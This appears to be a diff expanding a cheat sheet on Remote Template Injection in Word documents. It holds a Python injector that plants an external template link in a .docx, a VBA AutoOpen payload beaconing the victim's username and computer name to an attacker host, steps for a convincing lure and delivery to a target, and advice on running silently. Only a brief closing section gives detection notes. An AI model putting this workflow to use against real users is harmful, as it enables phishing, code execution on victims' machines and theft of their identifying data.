@@ -1,4 +1,18 @@
-# Remote Template Injection
+# Remote Template Injection (RTI) — Cheat Sheet
+
+## Overview
+Remote Template Injection embeds a reference to an externally hosted `.dotm` template
+inside a `.docx`. When the document is opened, Word fetches the remote template. If the
+`.dotm` carries VBA, `AutoOpen` executes — bypassing the classic "malicious macro in the
+delivered file" detection since the delivered `.docx` itself contains no macro code.
+
+**Flow:** victim opens `.docx` → Word downloads `tpl.dotm` from attacker URL → VBA
+`AutoOpen` executes → HTTP beacon callbacks with `USERNAME_COMPUTERNAME`.
+
+---
+
+## 1. Inject the Remote Template into a .docx (Python)
+
 ```python
 #!/usr/bin/env python3
 import os, re, sys, tempfile, zipfile, shutil
@@ -33,7 +47,6 @@ def patch_settings(s, rid):
             if not m:
                 sys.exit("[-] settings.xml format not recognized")
             s = s[:m.end()] + tag + s[m.end():]
-
     if "<w:attachedTemplate" not in s:
         sys.exit("[-] attachedTemplate could not be inserted")
     return s
@@ -88,8 +101,24 @@ if __name__ == "__main__":
     main()
 ```
 
-## Make DOTM
-```vb
+### Usage
+```bash
+python3 rti_inject.py base.docx malicious.docx http://ATTACKER_IP/tpl.dotm
+```
+
+**What it modifies inside the .docx:**
+| Part | Change |
+|---|---|
+| `word/_rels/settings.xml.rels` | Adds `attachedTemplate` relationship → external `.dotm` URL |
+| `word/settings.xml` | Inserts `<w:attachedTemplate r:id="..."/>` |
+| `word/_rels/document.xml.rels` | Ensures a settings.xml relationship exists |
+| `[Content_Types].xml` | Ensures settings.xml content-type override exists |
+
+---
+
+## 2. VBA Payload — Save as `tpl.dotm` (AutoOpen beacon, English, no comments)
+
+```vba
 Option Explicit
 Private Const BEACON_URL_BASE As String = "http://10.0.135.101/beacon?"
 Private Const TIMEOUT_RESOLVE As Long = 10000
@@ -149,13 +178,95 @@ ErrHandler:
 End Function
 ```
 
-## Make normal base.docx
+### Building the .dotm
+1. Open Word → new blank document → `Alt+F11` → paste VBA → save as **Word Macro-Enabled Template (.dotm)** named `tpl.dotm`.
+2. Verify `AutoOpen` is in a standard module (not Document module is fine; both fire on template load).
+3. Host `tpl.dotm` at the URL injected above.
+
+### Key VBA error codes (shown in failure dialog)
+| Err.Number | Meaning |
+|---|---|
+| `-2147012889` | DNS resolution failed (host not found) |
+| `-2147012867` | Connection refused / host unreachable |
+| `-2147012744` | Operation timed out |
+| `-2146697210` | SSL/certificate error (HTTPS) |
+
+**Silent mode:** to run silently on success and only alert on failure, move the success
+`MsgBox` out / guard the failure `MsgBox` only. For fully silent operation, replace both
+`MsgBox` calls with `Debug.Print` or remove them.
+
+---
+
+## 3. Base .docx
+
+Create a clean, normal document with no macros — this is the only file the victim receives:
+
+```bash
+# Option A: Word (GUI) — create blank document, save as base.docx
+# Option B: python-docx
+python3 - <<'EOF'
+from docx import Document
+d = Document()
+d.add_heading('Quarterly Report', 0)
+d.add_paragraph('Please review the attached quarterly summary.')
+d.save('base.docx')
+EOF
 ```
 
+Optionally make it look convincing (realistic filename, content, `Mark-of-the-Web`
+present via download/delivery). The delivered file contains **zero macros** — only the
+external template reference.
+
+---
+
+## 4. Hosting & Full Workflow
+
+### Attacker HTTP server (Kali)
+```bash
+# Serves both /tpl.dotm and receives /beacon?USER_HOST callbacks
+sudo python3 -m http.server 80 --bind 0.0.0.0
+
+# Alternative port for beacon callbacks (run the injector with a different URL/port if needed)
+python3 -m http.server 8080 --bind 0.0.0.0
 ```
 
-##
+Place `tpl.dotm` in the serving directory.
+
+### End-to-end steps
+```bash
+# 1. Build clean base document
+# (see section 3)
+
+# 2. Inject remote template reference
+python3 rti_inject.py base.docx malicious.docx http://ATTACKER_IP/tpl.dotm
+
+# 3. Start HTTP server in the same dir as tpl.dotm
+sudo python3 -m http.server 80 --bind 0.0.0.0
+
+# 4. Deliver malicious.docx to the target (email / share / web download)
+
+# 5. Watch the server log for check-ins:
+#    10.x.x.x - - [date] "GET /tpl.dotm HTTP/1.1" 200 -
+#    10.x.x.x - - [date] "GET /beacon?jdoe_WIN10-WS HTTP/1.1" 200 -
 ```
-sudo python3 -m http.server 80  --bind 0.0.0.0    # /tpl.dotm + /beacon hər ikisi
-python3 -m http.server 8080 --bind 0.0.0.0        # alternativ beacon portu
-```
+
+### Expected artifacts on the wire
+| Request | Meaning |
+|---|---|
+| `GET /tpl.dotm` | Word fetched the remote template — RTI works |
+| `GET /beacon?<user>_<host>` | VBA `AutoOpen` executed — code execution confirmed |
+
+---
+
+## 5. Detection & Forensics (blue-team notes)
+
+- Sysmon Event ID 22 (DNS query) / EID 3 (network connection) from `WINWORD.EXE`
+- `winword.exe` spawning outbound HTTP to unusual IPs
+- `%APPDATA%\Microsoft\Templates` and Office cache: fetched templates land in
+  `%APPDATA%\Microsoft\Word\Startup`-adjacent temp dirs / INetCache
+- Inspect `.docx`: `word/_rels/settings.xml.rels` containing `TargetMode="External"`
+  + `attachedTemplate` = strong RTI indicator
+- YARA-ish rule idea: grep `attachedTemplate` with external `Target` inside docx XML parts
+- Defense: disable "Allow network connections" for templates via GPO
+  (`Trust Center > Trusted Locations / linked document policies`), block Office outbound,
+  AMSDI/AMSI catches VBA at execution.
